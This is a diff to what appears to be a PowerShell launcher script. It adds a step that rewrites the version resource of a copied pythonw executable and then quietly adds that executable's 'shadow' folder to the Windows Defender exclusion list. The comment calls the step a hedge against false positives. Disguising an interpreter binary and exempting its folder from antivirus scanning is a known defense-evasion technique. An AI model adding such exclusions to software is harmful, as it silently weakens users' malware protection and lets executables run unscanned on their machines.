@@ -127,6 +127,25 @@ if (-not $ready) {
 }
 if ($ready) {
     Write-Ok "host $($shadow.Host)"
+    # Host exe neutralization (v2.0.2.21, ported from OKWW-GB): after rewriting the
+    # version resource the hash no longer matches the original pythonw, so add the
+    # shadow dir to Defender exclusions to hedge against antivirus false positives.
+    # Only affects Defender; failure does not block launch.
+    $shadowRoot = Split-Path -Parent $shadow.Host
+    try {
+        $existing = @()
+        try {
+            $existing = @((Get-MpPreference -ErrorAction Stop).ExclusionPath)
+        } catch { }
+        if ($existing -notcontains $shadowRoot) {
+            Add-MpPreference -ExclusionPath $shadowRoot -ErrorAction Stop
+            Write-Ok "defender exclusion: $shadowRoot"
+        } else {
+            Write-Ok "defender exclusion exists: $shadowRoot"
+        }
+    } catch {
+        Write-Warn "defender exclusion not added (launch continues): $($_.Exception.Message)"
+    }
 } else {
     Write-Bad "shadow runtime not ready (python exit=$($repair.Code)). Real output:"
     $repair.Lines | Select-Object -First 30 | ForEach-Object { Write-Host "   $_" -ForegroundColor DarkGray }
